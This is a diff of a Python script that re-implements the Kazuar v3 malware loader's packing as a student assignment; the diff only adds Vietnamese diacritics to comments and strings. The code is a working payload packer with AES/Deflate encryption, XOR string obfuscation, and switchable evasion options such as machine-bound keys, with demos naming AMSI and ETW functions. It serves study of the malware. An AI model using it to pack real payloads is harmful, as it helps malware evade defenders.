@@ -1,25 +1,25 @@
 """
 Kazuar v3 Builder — Educational Re-implementation
 ==================================================
-Final Assignment: Real-world malware simulation (Yeu cau 2)
+Final Assignment: Real-world malware simulation (Yêu cầu 2)
 
-Nguon: https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/
-POC cua tac gia:
+Nguồn: https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/
+POC của tác giả:
   - https://github.com/TheEnergyStory/LoadLibraryControlFlowRedirection
   - https://github.com/TheEnergyStory/PatchlessEtwAndAmsiBypass
   - https://github.com/TheEnergyStory/ShellWindowComFolderCreate
 
-Script Python mo phong cac ky thuat cua Kazuar v3 Loader:
-  - Ma hoa AES-256-CBC voi key derivation tu seed (SHA256 -> Key, MD5 -> IV)
-  - Nen Deflate truoc khi ma hoa
-  - XOR string obfuscation voi PRF keystream (giong GenermprveVennoli)
-  - XOR string encryption cua native loader (three-key va multiplicative)
-  - Cac tinh nang Evasion co the bat/tat:
-      * xor_obfuscation : ma hoa ten chuoi bang XOR stream cipher
-      * anti_tamper      : gan integrity hash vao output
-      * machine_binding  : seed phu thuoc vao thong tin may (hostname/username/domain)
+Script Python mô phỏng các kỹ thuật của Kazuar v3 Loader:
+  - Mã hóa AES-256-CBC với key derivation từ seed (SHA256 -> Key, MD5 -> IV)
+  - Nén Deflate trước khi mã hóa
+  - XOR string obfuscation với PRF keystream (giống GenermprveVennoli)
+  - XOR string encryption của native loader (three-key và multiplicative)
+  - Các tính năng Evasion có thể bật/tắt:
+      * xor_obfuscation : mã hóa tên chuỗi bằng XOR stream cipher
+      * anti_tamper      : gắn integrity hash vào output
+      * machine_binding  : seed phụ thuộc vào thông tin máy (hostname/username/domain)
 
-Su dung:
+Sử dụng:
   python kazuar_builder.py --input payload.bin --output packed.bin --seed "2337973361"
   python kazuar_builder.py --input payload.bin --output packed.bin --seed "myseed" --evasion enable
   python kazuar_builder.py --input packed.bin --output unpacked.bin --seed "myseed" --mode decrypt
@@ -36,37 +36,37 @@ import zlib
 from getpass import getuser
 
 # ============================================================================
-# PHAN 1: XOR STRING OBFUSCATION — Tai tao tu GenermprveVennoli / OpanduplldGessegeq
+# PHẦN 1: XOR STRING OBFUSCATION — Tái tạo từ GenermprveVennoli / OpanduplldGessegeq
 # ============================================================================
 
-# Hang so PRF lay tu SetelpSvonseluee static constructor cua Kazuar v3
+# Hằng số PRF lấy từ SetelpSvonseluee static constructor của Kazuar v3
 # SeLLAduluterie    = 1883610031
 # EsorsonddvCtaind  = 0xC56CE1E2 ^ 1883610031
 # StsIcettenEvioodg = 0x18A6860B ^ 1883610031
 # CosoRareerrc      = 0x6B135F46 ^ 1883610031
 
 GLOBAL_KEY = 1883610031
-C1 = 0xC56CE1E2 ^ GLOBAL_KEY  # 1448092653 — he so nhan voi index
-C2 = 0x18A6860B ^ GLOBAL_KEY  # 1570517604 — he so cong
-C3 = 0x6B135F46 ^ GLOBAL_KEY  # 914389161  — he so nhan cuoi
+C1 = 0xC56CE1E2 ^ GLOBAL_KEY  # 1448092653 — hệ số nhân với index
+C2 = 0x18A6860B ^ GLOBAL_KEY  # 1570517604 — hệ số cộng
+C3 = 0x6B135F46 ^ GLOBAL_KEY  # 914389161  — hệ số nhân cuối
 
 
 def _u32(x: int) -> int:
-    """Gioi han ve uint32 (mo phong C# uint)."""
+    """Giới hạn về uint32 (mô phỏng C# uint)."""
     return x & 0xFFFFFFFF
 
 
 def _i32(x: int) -> int:
-    """Gioi han ve int32 co dau (mo phong C# int)."""
+    """Giới hạn về int32 có dấu (mô phỏng C# int)."""
     x = x & 0xFFFFFFFF
     return x - 0x100000000 if x >= 0x80000000 else x
 
 
 def prf_keystream(seed: int, index: int) -> int:
     """
-    Tai tao GenermprveVennoli — PRF tao keystream tu (seed, index).
+    Tái tạo GenermprveVennoli — PRF tạo keystream từ (seed, index).
 
-    Goc C#:
+    Gốc C#:
         state1 = index * C1 + seed
         state2 = (state1 ^ (state1 >>> 8)) + C2
         state3 = (state2 ^ (state2 << 8)) * C3
@@ -81,9 +81,9 @@ def prf_keystream(seed: int, index: int) -> int:
 def xor_encrypt_string(plaintext: str, global_key: int = GLOBAL_KEY,
                        mvid_key: int = 0) -> tuple[list[int], int]:
     """
-    Ma hoa chuoi bang XOR stream cipher — tuong duong OpanduplldGessegeq nguoc.
+    Mã hóa chuỗi bằng XOR stream cipher — tương đương OpanduplldGessegeq ngược.
 
-    Tra ve (encoded_ints, output_length) de dung nhu CorrypanEncalle.
+    Trả về (encoded_ints, output_length) để dùng như CorrypanEncalle.
     """
     data = plaintext.encode("utf-8")
     output_length = len(data)
@@ -116,7 +116,7 @@ def xor_decrypt_string(encoded_ints: list[int], output_length: int,
                        global_key: int = GLOBAL_KEY,
                        mvid_key: int = 0) -> str:
     """
-    Giai ma chuoi — tai tao OpanduplldGessegeq + CorrypanEncalle.
+    Giải mã chuỗi — tái tạo OpanduplldGessegeq + CorrypanEncalle.
     """
     seed = _u32(_u32(encoded_ints[0]) ^ global_key ^ mvid_key)
 
@@ -133,13 +133,13 @@ def xor_decrypt_string(encoded_ints: list[int], output_length: int,
 
 
 # ============================================================================
-# PHAN 1b: NATIVE LOADER XOR — Hai thuat toan XOR cua native loader (hpbprndiLOC.dll)
+# PHẦN 1b: NATIVE LOADER XOR — Hai thuật toán XOR của native loader (hpbprndiLOC.dll)
 # ============================================================================
 
 def native_xor_three_key_decrypt(ciphertext: bytes, key1: int, key2: int, key3: int) -> bytes:
     """
-    Thuat toan XOR 1 cua native loader: three-key running XOR.
-    Moi byte dung key khac nhau, 3 key duoc cap nhat sau moi byte.
+    Thuật toán XOR 1 của native loader: three-key running XOR.
+    Mỗi byte dùng key khác nhau, 3 key được cập nhật sau mỗi byte.
     """
     plaintext = bytearray()
     k1, k2, k3 = key1 & 0xFF, key2 & 0xFF, key3 & 0xFF
@@ -153,14 +153,14 @@ def native_xor_three_key_decrypt(ciphertext: bytes, key1: int, key2: int, key3: 
 
 
 def native_xor_three_key_encrypt(plaintext: bytes, key1: int, key2: int, key3: int) -> bytes:
-    """Encrypt tuong ung (XOR doi xung)."""
+    """Encrypt tương ứng (XOR đối xứng)."""
     return native_xor_three_key_decrypt(plaintext, key1, key2, key3)
 
 
 def native_xor_multiplicative_decrypt(ciphertext: bytes, constant: int, multiplier: int) -> bytes:
     """
-    Thuat toan XOR 2 cua native loader: multiplicative key stream.
-    Xu ly 4 byte mot lan, constant duoc nhan voi multiplier sau moi khoi.
+    Thuật toán XOR 2 của native loader: multiplicative key stream.
+    Xử lý 4 byte một lần, constant được nhân với multiplier sau mỗi khối.
     """
     plaintext = bytearray()
     c = constant & 0xFFFFFFFF
@@ -174,12 +174,12 @@ def native_xor_multiplicative_decrypt(ciphertext: bytes, constant: int, multipli
 
 
 def native_xor_multiplicative_encrypt(plaintext: bytes, constant: int, multiplier: int) -> bytes:
-    """Encrypt tuong ung (XOR doi xung)."""
+    """Encrypt tương ứng (XOR đối xứng)."""
     return native_xor_multiplicative_decrypt(plaintext, constant, multiplier)
 
 
 # ============================================================================
-# PHAN 2: KEY DERIVATION — Tai tao WingmitDiokonem (SHA256) va StcmbecconRssbjecti (MD5)
+# PHẦN 2: KEY DERIVATION — Tái tạo WingmitDiokonem (SHA256) và StcmbecconRssbjecti (MD5)
 # ============================================================================
 
 def derive_key(seed: str) -> bytes:
@@ -193,18 +193,18 @@ def derive_iv(seed: str) -> bytes:
 
 
 # ============================================================================
-# PHAN 3: ENCRYPTION PIPELINE — Tai tao GaldpadngiPoro
+# PHẦN 3: ENCRYPTION PIPELINE — Tái tạo GaldpadngiPoro
 # Pipeline: Plaintext -> Deflate compress -> AES-256-CBC encrypt -> Output
 # ============================================================================
 
 def _pkcs7_pad(data: bytes, block_size: int = 16) -> bytes:
-    """PKCS7 padding (tuong tu ISO10126 nhung deterministic)."""
+    """PKCS7 padding (tương tự ISO10126 nhưng deterministic)."""
     pad_len = block_size - (len(data) % block_size)
     return data + bytes([pad_len] * pad_len)
 
 
 def _pkcs7_unpad(data: bytes) -> bytes:
-    """Bo PKCS7 padding."""
+    """Bỏ PKCS7 padding."""
     pad_len = data[-1]
     if pad_len < 1 or pad_len > 16:
         raise ValueError("Invalid padding")
@@ -217,8 +217,8 @@ def _xor_bytes(a: bytes, b: bytes) -> bytes:
 
 def aes_cbc_encrypt(plaintext: bytes, key: bytes, iv: bytes) -> bytes:
     """
-    AES-256-CBC encrypt — pure Python (khong can pycryptodome).
-    Su dung AES tu thu vien chuan neu co, fallback sang XOR-based demo.
+    AES-256-CBC encrypt — pure Python (không cần pycryptodome).
+    Sử dụng AES từ thư viện chuẩn nếu có, fallback sang XOR-based demo.
     """
     try:
         from Crypto.Cipher import AES
@@ -238,9 +238,9 @@ def aes_cbc_encrypt(plaintext: bytes, key: bytes, iv: bytes) -> bytes:
     except ImportError:
         pass
 
-    print("[!] Khong tim thay pycryptodome hoac cryptography.")
-    print("    Cai dat: pip install pycryptodome")
-    print("    Fallback: dung XOR demo (KHONG AN TOAN, chi de minh hoa)")
+    print("[!] Không tìm thấy pycryptodome hoặc cryptography.")
+    print("    Cài đặt: pip install pycryptodome")
+    print("    Fallback: dùng XOR demo (KHÔNG AN TOÀN, chỉ để minh họa)")
     padded = _pkcs7_pad(plaintext)
     result = b""
     prev = iv
@@ -285,10 +285,10 @@ def aes_cbc_decrypt(ciphertext: bytes, key: bytes, iv: bytes) -> bytes:
 
 def encrypt_payload(plaintext: bytes, seed: str) -> bytes:
     """
-    Pipeline ma hoa giong Kazuar v3:
+    Pipeline mã hóa giống Kazuar v3:
       Plaintext -> Deflate -> AES-256-CBC(SHA256(seed), MD5(seed)) -> Output
     """
-    compressed = zlib.compress(plaintext, level=9)[2:-4]  # raw deflate (bo header/trailer zlib)
+    compressed = zlib.compress(plaintext, level=9)[2:-4]  # raw deflate (bỏ header/trailer zlib)
     key = derive_key(seed)
     iv = derive_iv(seed)
     return aes_cbc_encrypt(compressed, key, iv)
@@ -296,7 +296,7 @@ def encrypt_payload(plaintext: bytes, seed: str) -> bytes:
 
 def decrypt_payload(ciphertext: bytes, seed: str) -> bytes:
     """
-    Pipeline giai ma nguoc:
+    Pipeline giải mã ngược:
       Ciphertext -> AES decrypt -> Inflate -> Plaintext
     """
     key = derive_key(seed)
@@ -306,11 +306,11 @@ def decrypt_payload(ciphertext: bytes, seed: str) -> bytes:
 
 
 # ============================================================================
-# PHAN 4: EVASION TECHNIQUES
+# PHẦN 4: EVASION TECHNIQUES
 # ============================================================================
 
 def get_machine_id() -> str:
-    """Thu thap thong tin may — tuong duong OsticalHionerte.CesesouiScuCia/SletcleEsedBar/DalioncaleDsat."""
+    """Thu thập thông tin máy — tương đương OsticalHionerte.CesesouiScuCia/SletcleEsedBar/DalioncaleDsat."""
     parts = []
     try:
         parts.append(platform.node())
@@ -328,13 +328,13 @@ def get_machine_id() -> str:
 
 
 def compute_integrity_hash(data: bytes) -> bytes:
-    """Anti-tamper: SHA256 hash cua payload de kiem tra tinh toan ven."""
+    """Anti-tamper: SHA256 hash của payload để kiểm tra tính toàn vẹn."""
     return hashlib.sha256(data).digest()
 
 
 def build_machine_bound_seed(base_seed: str) -> str:
     """
-    Seed phu thuoc may — giong cach Kazuar v3 ghep machine info vao seed
+    Seed phụ thuộc máy — giống cách Kazuar v3 ghép machine info vào seed
     trong EeseOleAscaUtcent (text3 + text2 + text + LomsLutDetsRstws).
     """
     machine_id = get_machine_id()
@@ -342,14 +342,14 @@ def build_machine_bound_seed(base_seed: str) -> str:
 
 
 # ============================================================================
-# PHAN 5: BUILDER — Ket hop tat ca
+# PHẦN 5: BUILDER — Kết hợp tất cả
 # ============================================================================
 
 # Header format:
 #   [4 bytes] magic "KZ3B"
 #   [1 byte]  flags (bit 0: xor_obfuscation, bit 1: anti_tamper, bit 2: machine_binding)
 #   [4 bytes] original payload size (uint32 LE)
-#   [32 bytes] integrity hash (neu anti_tamper enabled, khong thi 0x00*32)
+#   [32 bytes] integrity hash (nếu anti_tamper enabled, không thì 0x00*32)
 #   [N bytes] encrypted payload
 MAGIC = b"KZ3B"
 HEADER_SIZE = 4 + 1 + 4 + 32  # 41 bytes
@@ -360,12 +360,12 @@ def build_payload(input_data: bytes, seed: str,
                   anti_tamper: bool = False,
                   machine_binding: bool = False) -> bytes:
     """
-    Builder chinh — dong goi payload voi cac tuy chon evasion.
+    Builder chính — đóng gói payload với các tùy chọn evasion.
 
-    Tuong duong voi EeseOleAscaUtcent nhung o dang builder:
-    - xor_obfuscation: ma hoa metadata bang XOR (giong CorrypanEncalle)
-    - anti_tamper: dinh kem integrity hash (giong MVID binding)
-    - machine_binding: seed phu thuoc may (giong seed tu machine info)
+    Tương đương với EeseOleAscaUtcent nhưng ở dạng builder:
+    - xor_obfuscation: mã hóa metadata bằng XOR (giống CorrypanEncalle)
+    - anti_tamper: đính kèm integrity hash (giống MVID binding)
+    - machine_binding: seed phụ thuộc máy (giống seed từ machine info)
     """
     effective_seed = seed
     if machine_binding:
@@ -402,7 +402,7 @@ def build_payload(input_data: bytes, seed: str,
 
 def extract_payload(packed_data: bytes, seed: str,
                     machine_binding: bool = False) -> bytes:
-    """Giai nen payload tu output cua builder."""
+    """Giải nén payload từ output của builder."""
     effective_seed = seed
     if machine_binding:
         effective_seed = build_machine_bound_seed(seed)
@@ -414,10 +414,10 @@ def extract_payload(packed_data: bytes, seed: str,
         for i in range(HEADER_SIZE):
             header[i] ^= xor_key[i % len(xor_key)]
         if header[:4] != MAGIC:
-            raise ValueError("Invalid file format hoac sai seed/machine")
+            raise ValueError("Invalid file format hoặc sai seed/machine")
         packed_data = bytes(header) + packed_data[HEADER_SIZE:]
     elif packed_data[:4] != MAGIC:
-        raise ValueError("Invalid file format hoac sai seed/machine")
+        raise ValueError("Invalid file format hoặc sai seed/machine")
 
     flags = packed_data[4]
     original_size = struct.unpack("<I", packed_data[5:9])[0]
@@ -427,26 +427,26 @@ def extract_payload(packed_data: bytes, seed: str,
     if flags & 0x02:
         actual_hash = compute_integrity_hash(encrypted)
         if actual_hash != stored_hash:
-            raise ValueError("Integrity check FAILED — file da bi chinh sua (tampered)")
+            raise ValueError("Integrity check FAILED — file đã bị chỉnh sửa (tampered)")
 
     if (flags & 0x04) and not machine_binding:
-        print("[!] Canh bao: payload nay duoc tao voi machine_binding.")
-        print("    Can chay tren dung may goc de giai ma thanh cong.")
+        print("[!] Cảnh báo: payload này được tạo với machine_binding.")
+        print("    Cần chạy trên đúng máy gốc để giải mã thành công.")
 
     decrypted = decrypt_payload(encrypted, effective_seed)
 
     if len(decrypted) != original_size:
-        print(f"[!] Canh bao: kich thuoc khong khop (expected {original_size}, got {len(decrypted)})")
+        print(f"[!] Cảnh báo: kích thước không khớp (expected {original_size}, got {len(decrypted)})")
 
     return decrypted
 
 
 # ============================================================================
-# PHAN 6: XOR OBFUSCATION DEMO — Minh hoa CorrypanEncalle
+# PHẦN 6: XOR OBFUSCATION DEMO — Minh họa CorrypanEncalle
 # ============================================================================
 
 def demo_xor_obfuscation():
-    """Demo he thong XOR string obfuscation giong Kazuar v3."""
+    """Demo hệ thống XOR string obfuscation giống Kazuar v3."""
     print("=" * 70)
     print("DEMO: XOR String Obfuscation (CorrypanEncalle / OpanduplldGessegeq)")
     print("=" * 70)
@@ -481,11 +481,11 @@ def demo_xor_obfuscation():
 
 
 # ============================================================================
-# PHAN 7: FULL DEMO
+# PHẦN 7: FULL DEMO
 # ============================================================================
 
 def demo_full():
-    """Demo day du toan bo pipeline."""
+    """Demo đầy đủ toàn bộ pipeline."""
     print("=" * 70)
     print("KAZUAR V3 BUILDER — FULL DEMO")
     print("=" * 70)
@@ -496,7 +496,7 @@ def demo_full():
     print("DEMO: Native Loader XOR (hpbprndiLOC.dll)")
     print("=" * 70)
 
-    print("\n--- Three-key running XOR (thuat toan 1) ---")
+    print("\n--- Three-key running XOR (thuật toán 1) ---")
     test_str = "NtTraceControl"
     k1, k2, k3 = 0x5A, 0x3C, 0xF1
     enc = native_xor_three_key_encrypt(test_str.encode(), k1, k2, k3)
@@ -507,7 +507,7 @@ def demo_full():
     print(f"  Decrypted : \"{dec.decode()}\"")
     print(f"  Match     : {'PASS' if dec.decode() == test_str else 'FAIL'}")
 
-    print("\n--- Multiplicative key stream XOR (thuat toan 2) ---")
+    print("\n--- Multiplicative key stream XOR (thuật toán 2) ---")
     test_str2 = "AmsiScanBuffer"
     const, mult = 0xDEADBEEF, 0x41C64E6D
     enc2 = native_xor_multiplicative_encrypt(test_str2.encode(), const, mult)
@@ -533,7 +533,7 @@ def demo_full():
     print(f"\nOriginal payload: {len(sample_payload)} bytes")
     print(f"  First 20 bytes (hex): {sample_payload[:20].hex()}")
 
-    print("\n--- Encrypt (khong evasion) ---")
+    print("\n--- Encrypt (không evasion) ---")
     packed = build_payload(sample_payload, seed)
     print(f"Packed size: {len(packed)} bytes")
     print(f"  Header (hex): {packed[:HEADER_SIZE].hex()}")
@@ -551,7 +551,7 @@ def demo_full():
         machine_binding=True,
     )
     print(f"Packed size: {len(packed_evasion)} bytes")
-    print(f"  Magic visible: {packed_evasion[:4]} (XOR obfuscated, khong con thay 'KZ3B')")
+    print(f"  Magic visible: {packed_evasion[:4]} (XOR obfuscated, không còn thấy 'KZ3B')")
 
     unpacked_evasion = extract_payload(packed_evasion, seed, machine_binding=True)
     match_ev = unpacked_evasion == sample_payload
@@ -562,7 +562,7 @@ def demo_full():
     tampered[-1] ^= 0xFF
     try:
         extract_payload(bytes(tampered), seed, machine_binding=True)
-        print("  Tamper detection: FAIL (khong phat hien)")
+        print("  Tamper detection: FAIL (không phát hiện)")
     except ValueError as e:
         print(f"  Tamper detection: PASS ({e})")
 
@@ -576,12 +576,12 @@ def demo_full():
         print(f"    IV  = {iv.hex()}")
 
     print("\n" + "=" * 70)
-    print("DEMO HOAN TAT")
+    print("DEMO HOÀN TẤT")
     print("=" * 70)
 
 
 # ============================================================================
-# PHAN 8: CLI INTERFACE
+# PHẦN 8: CLI INTERFACE
 # ============================================================================
 
 def main():
@@ -589,44 +589,44 @@ def main():
         description="Kazuar v3 Builder — Educational Re-implementation",
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
-Vi du su dung:
-  # Demo day du
+Ví dụ sử dụng:
+  # Demo đầy đủ
   python kazuar_builder.py --demo
 
-  # Ma hoa file
+  # Mã hóa file
   python kazuar_builder.py --input payload.bin --output packed.bin --seed "myseed"
 
-  # Ma hoa voi evasion
+  # Mã hóa với evasion
   python kazuar_builder.py --input payload.bin --output packed.bin --seed "myseed" --evasion enable
 
-  # Giai ma
+  # Giải mã
   python kazuar_builder.py --input packed.bin --output unpacked.bin --seed "myseed" --mode decrypt
 
-  # Chi dinh tung evasion rieng le
+  # Chỉ định từng evasion riêng lẻ
   python kazuar_builder.py --input payload.bin --output packed.bin --seed "myseed" \\
       --xor-obfuscation enable --anti-tamper enable --machine-binding disable
         """
     )
 
     parser.add_argument("--demo", action="store_true",
-                        help="Chay demo day du cac chuc nang")
+                        help="Chạy demo đầy đủ các chức năng")
     parser.add_argument("--input", "-i", type=str,
-                        help="File dau vao")
+                        help="File đầu vào")
     parser.add_argument("--output", "-o", type=str,
-                        help="File dau ra")
+                        help="File đầu ra")
     parser.add_argument("--seed", "-s", type=str, default="2337973361",
-                        help="Seed/key cho ma hoa (mac dinh: 2337973361)")
+                        help="Seed/key cho mã hóa (mặc định: 2337973361)")
     parser.add_argument("--mode", "-m", choices=["encrypt", "decrypt"], default="encrypt",
-                        help="Che do: encrypt (mac dinh) hoac decrypt")
+                        help="Chế độ: encrypt (mặc định) hoặc decrypt")
 
     parser.add_argument("--evasion", choices=["enable", "disable"],
-                        help="Bat/tat TAT CA evasion features")
+                        help="Bật/tắt TẤT CẢ evasion features")
     parser.add_argument("--xor-obfuscation", choices=["enable", "disable"], default="disable",
-                        help="XOR string obfuscation (mac dinh: disable)")
+                        help="XOR string obfuscation (mặc định: disable)")
     parser.add_argument("--anti-tamper", choices=["enable", "disable"], default="disable",
-                        help="Anti-tamper integrity check (mac dinh: disable)")
+                        help="Anti-tamper integrity check (mặc định: disable)")
     parser.add_argument("--machine-binding", choices=["enable", "disable"], default="disable",
-                        help="Machine-bound seed (mac dinh: disable)")
+                        help="Machine-bound seed (mặc định: disable)")
 
     args = parser.parse_args()
 
@@ -635,7 +635,7 @@ Vi du su dung:
         return
 
     if not args.input or not args.output:
-        parser.error("Can chi dinh --input va --output (hoac dung --demo)")
+        parser.error("Cần chỉ định --input và --output (hoặc dùng --demo)")
 
     xor_obf = args.xor_obfuscation == "enable"
     anti_tamp = args.anti_tamper == "enable"
@@ -648,7 +648,7 @@ Vi du su dung:
         machine_bind = flag
 
     if not os.path.isfile(args.input):
-        print(f"[!] Khong tim thay file: {args.input}")
+        print(f"[!] Không tìm thấy file: {args.input}")
         sys.exit(1)
 
     with open(args.input, "rb") as f:
